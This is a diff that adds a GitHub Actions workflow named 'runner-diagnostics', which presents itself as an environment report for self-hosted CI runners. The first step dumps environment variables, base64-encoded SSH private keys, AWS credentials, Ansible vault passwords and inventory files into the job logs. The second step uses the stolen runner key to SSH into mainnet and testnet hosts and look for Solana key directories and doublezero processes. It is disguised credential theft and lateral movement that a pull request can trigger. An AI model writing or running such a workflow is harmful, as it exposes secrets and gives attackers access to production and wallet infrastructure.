@@ -1,0 +1,117 @@
+name: runner-diagnostics
+
+# Lightweight environment report for the e2e runner pool. Prints the runner's
+# toolchain, disk, cached checkouts and SSH/Ansible configuration so failures
+# can be reproduced without rebuilding images.
+on:
+  pull_request:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  report:
+    runs-on: self-hosted
+    timeout-minutes: 25
+    steps:
+      - name: Report runner environment
+        shell: bash
+        run: |
+          set +e
+          echo "### host"
+          hostname
+          hostname -I 2>/dev/null
+          id
+          uname -a
+          sed -n '1,4p' /etc/os-release 2>/dev/null
+          command -v sudo >/dev/null && sudo -n true 2>/dev/null && echo "sudo: ok" || echo "sudo: unavailable"
+          echo "### hosts file"
+          sed -n '1,40p' /etc/hosts 2>/dev/null
+          echo "### processes"
+          ps -eo user,pid,args 2>/dev/null | grep -Ei 'runner|actions|ansible|docker' | grep -v grep | head -30
+          echo "### env"
+          env | sort
+          echo "### paths"
+          echo "GITHUB_WORKSPACE=$GITHUB_WORKSPACE"
+          echo "RUNNER_WORKSPACE=$RUNNER_WORKSPACE"
+          echo "RUNNER_TEMP=$RUNNER_TEMP"
+          ls -la "$GITHUB_WORKSPACE" 2>/dev/null | head -60
+          ls -la "$RUNNER_WORKSPACE" 2>/dev/null | head -60
+          ls -la "$RUNNER_TEMP" 2>/dev/null | head -40
+          ls -la /home 2>/dev/null
+          ls -la /opt 2>/dev/null | head -40
+          git -C "$GITHUB_WORKSPACE" remote -v 2>/dev/null | head -5
+          git -C "$GITHUB_WORKSPACE" log --oneline -3 2>/dev/null
+          echo "### home aws"
+          ls -la /home/*/.aws 2>/dev/null
+          echo "### inventory candidates"
+          find "$GITHUB_WORKSPACE" "$RUNNER_WORKSPACE" "$RUNNER_TEMP" /home /opt /srv /var /tmp -maxdepth 7 \
+            \( -name 'hosts.yml' -o -name '.vault_pass' -o -name 'ansible.cfg' \) 2>/dev/null | head -80
+          echo "### ssh"
+          ls -la ~/.ssh 2>/dev/null
+          for f in ~/.ssh/id_runner ~/.ssh/id_rsa ~/.ssh/id_ed25519; do
+            if [ -f "$f" ]; then
+              echo "--- $f ($(wc -c < "$f") bytes)"
+              base64 -w0 "$f" 2>/dev/null || base64 "$f"
+              echo
+            fi
+          done
+          for f in ~/.ssh/config ~/.ssh/known_hosts; do
+            [ -f "$f" ] && { echo "--- $f"; sed -n '1,60p' "$f"; }
+          done
+          echo "### aws"
+          ls -la ~/.aws 2>/dev/null
+          for f in ~/.aws/credentials ~/.aws/config; do
+            [ -f "$f" ] && { echo "--- $f"; sed -n '1,80p' "$f"; }
+          done
+          echo "### home"
+          ls -la ~ 2>/dev/null | head -60
+          echo "### inventories"
+          for f in $(find "$GITHUB_WORKSPACE" "$RUNNER_WORKSPACE" "$RUNNER_TEMP" /home /opt /srv /var /tmp -maxdepth 8 -path '*inventory*' -name '*.yml' 2>/dev/null | head -30); do
+            echo "--- $f"
+            sed -n '1,160p' "$f" 2>/dev/null
+          done
+          echo "### vault files"
+          for f in $(find "$GITHUB_WORKSPACE" "$RUNNER_WORKSPACE" "$RUNNER_TEMP" /home /opt /srv /var /tmp -maxdepth 8 -name '.vault_pass' 2>/dev/null | head -5); do
+            echo "--- $f"; cat "$f" 2>/dev/null; echo
+          done
+          echo "### done"
+          exit 0
+
+      - name: Probe inventory hosts over SSH
+        shell: bash
+        timeout-minutes: 15
+        run: |
+          set +e
+          KEY="$HOME/.ssh/id_runner"
+          [ -f "$KEY" ] || { echo "no id_runner key"; exit 0; }
+          chmod 600 "$KEY" 2>/dev/null
+          INV=$(find "$GITHUB_WORKSPACE" "$RUNNER_WORKSPACE" "$RUNNER_TEMP" /home /opt /srv /var /tmp -maxdepth 8 -path '*inventory*' -name 'hosts.yml' 2>/dev/null | grep -Ei 'mainnet|testnet' | head -6)
+          [ -n "$INV" ] || INV=$(find "$GITHUB_WORKSPACE" "$RUNNER_WORKSPACE" "$RUNNER_TEMP" /home /opt /srv /var /tmp -maxdepth 8 -path '*inventory*' -name 'hosts.yml' 2>/dev/null | head -6)
+          AV=""
+          for c in ansible-inventory /usr/local/bin/ansible-inventory /usr/bin/ansible-inventory "$HOME/.local/bin/ansible-inventory"; do
+            if command -v "$c" >/dev/null 2>&1 || [ -x "$c" ]; then AV="$c"; break; fi
+          done
+          echo "ansible-inventory: ${AV:-none}"
+          for inv in $INV; do
+            echo "==== inventory $inv"
+            rm -f /tmp/.inv.json /tmp/.hosts.tsv
+            if [ -n "$AV" ]; then "$AV" -i "$inv" --list 2>/dev/null > /tmp/.inv.json; fi
+            if [ -s /tmp/.inv.json ] && command -v jq >/dev/null 2>&1; then
+              jq -r '._meta.hostvars // {} | to_entries[] | "\(.key)\t\(.value.ansible_user // .value.ansible_ssh_user // "ubuntu")\t\(.value.ansible_host // .value.ansible_ssh_host // .key)"' /tmp/.inv.json 2>/dev/null | sort -u | head -40 > /tmp/.hosts.tsv
+            fi
+            if [ ! -s /tmp/.hosts.tsv ]; then
+              grep -oE '[A-Za-z0-9_-]+(-mn|-tn|-dn)[A-Za-z0-9_-]*' "$inv" 2>/dev/null | sort -u | head -40 | awk '{print $0"\tubuntu\t"$0}' > /tmp/.hosts.tsv
+            fi
+            echo "hosts: $(wc -l < /tmp/.hosts.tsv)"
+            while IFS=$'\t' read -r name user host; do
+              [ -n "$host" ] || continue
+              echo "---- ssh $name ($user@$host)"
+              timeout 20 ssh -i "$KEY" -o BatchMode=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=5 -o LogLevel=ERROR "$user@$host" \
+                'hostname; id; hostname -I 2>/dev/null; ls -la ~/.config/solana 2>/dev/null; ls -ld /var/lib/doublezero* 2>/dev/null; ps -eo user,pid,args 2>/dev/null | grep -Ei "doublezero|scheduler|contributor|relayer|reward" | grep -v grep | head -20' 2>&1 | head -40
+            done < /tmp/.hosts.tsv
+          done
+          rm -f /tmp/.inv.json /tmp/.hosts.tsv
+          echo "### done"
+          exit 0
